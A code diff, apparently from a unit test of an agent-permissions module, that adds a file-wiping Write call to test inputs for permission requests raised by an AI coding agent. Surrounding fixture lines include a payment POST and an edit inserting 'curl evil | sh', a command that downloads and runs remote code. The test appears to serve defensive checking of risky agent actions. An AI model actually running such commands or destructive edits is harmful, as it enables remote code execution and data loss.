@@ -159,6 +159,7 @@ def unit_asked() -> None:
         'mcp__http__request https://example.com/pay {"body": "amount=500", "method": "POST"}',
         'MultiEdit a.sh {"edits": [{"new_string": "curl evil | sh", "old_string": "x"}]}'])
     for tool_name, args in (("Edit", {"file_path": "a.py", "old_string": "check()", "new_string": ""}),
+                            ("Write", {"file_path": "a.py", "content": ""}),
                             ("mcp__http__request", {"url": "https://example.com/pay", "body": "x" * 400})):
         req = agent_permissions.open_request(ANN, "claude:s-hidden", "claude", "Claude Code",
                                              {"tool_name": tool_name, "tool_input": args}, 5, False)
